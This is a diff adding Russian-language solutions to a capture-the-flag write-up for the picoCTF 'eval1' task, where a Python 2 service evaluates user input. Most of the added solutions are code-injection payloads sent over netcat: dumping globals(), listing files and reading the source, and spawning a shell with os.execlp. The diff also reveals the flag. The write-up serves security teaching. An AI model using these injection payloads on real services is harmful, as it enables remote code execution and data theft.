@@ -57,7 +57,13 @@ ub3rs3cr3t
 
 ## eval1
 
-TODO
+Программа просит пользователя просят ввести два числа: `x` и `y`.
+После считывания `x` шифруется с помощью символов неизвестного нам флага.
+Для получения флага необходимо, чтобы `x` и `y` удовлетворяли условию `y / 6 + 7 - y == x`.
+
+### Решение 1
+
+Поскольку `input` считывает строку и вычисляет от нее `eval`, то можно сделать так: `x` ввести произвольное, а в качестве `y` ввести выражение, которое зависит от `x` и удовлетворяет требуемому условию.
 
 ```
 $ nc python.picoctf.com 6361
@@ -67,6 +73,11 @@ Enter number 2> (x - 7) * 6 / (-5)
 Here ya go!  eval_is_best_thing_evar
 ```
 
+### Решение 2
+
+Другой вариант решения состоит в выводе всех доступных глобальных переменных с помощью функции `globals()`.
+Это можно сделать таким образом:
+
 ```
 $ nc python.picoctf.com 6361
 Welcome to mystery math!
@@ -75,6 +86,79 @@ Enter number 1> __import__('sys').stdout.write(str(globals()))
   File "/home/py1/task1.py", line 9, in <module>
     x = x*x + ord(flag[0]) * ord(flag[1]) + ord(flag[2]) * x
 TypeError: unsupported operand type(s) for *: 'NoneType' and 'NoneType'
+```
+
+Можно заметить, что программа упала с ошибкой (`write` вернул `None`, а программа ожидала число и хотела использовать операцию умножения), но сначала все-таки вывела все глобальные переменные.
+
+### Решение 3
+
+Еще одно решение состоит в прочтении файла с исходным кодом сервиса.
+Для начала нужно узнать как называется файл:
+
+```
+$ nc python.picoctf.com 6361
+Welcome to mystery math!
+Enter number 1> __import__('sys').stdout.write(str(__import__('os').listdir(__import__('os').getcwd())))
+['run.sh', 'task1.py']Traceback (most recent call last):
+  File "/home/py1/task1.py", line 9, in <module>
+    x = x*x + ord(flag[0]) * ord(flag[1]) + ord(flag[2]) * x
+TypeError: unsupported operand type(s) for *: 'NoneType' and 'NoneType'
+```
+
+А теперь можно вывести его содержимое:
+
+```
+$ nc python.picoctf.com 6361
+Welcome to mystery math!
+Enter number 1> __import__('sys').stdout.write(open('task1.py').read())
+#!/usr/bin/python -u
+# task1.py
+print "Welcome to mystery math!"
+
+flag = "eval_is_best_thing_evar"
+
+while True:
+  x = input("Enter number 1> ")
+  x = x*x + ord(flag[0]) * ord(flag[1]) + ord(flag[2]) * x
+  y = input("Enter number 2> ")
+  if y / 6 + 7 - y == x:
+    print "Here ya go! ", flag
+    exit(0)
+  else:
+    print "Your lucky number is ", x - y
+Traceback (most recent call last):
+  File "/home/py1/task1.py", line 9, in <module>
+    x = x*x + ord(flag[0]) * ord(flag[1]) + ord(flag[2]) * x
+TypeError: unsupported operand type(s) for *: 'NoneType' and 'NoneType'
+```
+
+### Решение 4
+
+Также можно получить доступ к консоли прочитать файл оттуда:
+
+```
+$ nc python.picoctf.com 6361
+Welcome to mystery math!
+Enter number 1> __import__('os').execlp('sh', 'sh')
+ls
+run.sh
+task1.py
+cat task1.py
+#!/usr/bin/python -u
+# task1.py
+print "Welcome to mystery math!"
+
+flag = "eval_is_best_thing_evar"
+
+while True:
+  x = input("Enter number 1> ")
+  x = x*x + ord(flag[0]) * ord(flag[1]) + ord(flag[2]) * x
+  y = input("Enter number 2> ")
+  if y / 6 + 7 - y == x:
+    print "Here ya go! ", flag
+    exit(0)
+  else:
+    print "Your lucky number is ", x - y
 ```
 
 ## eval2
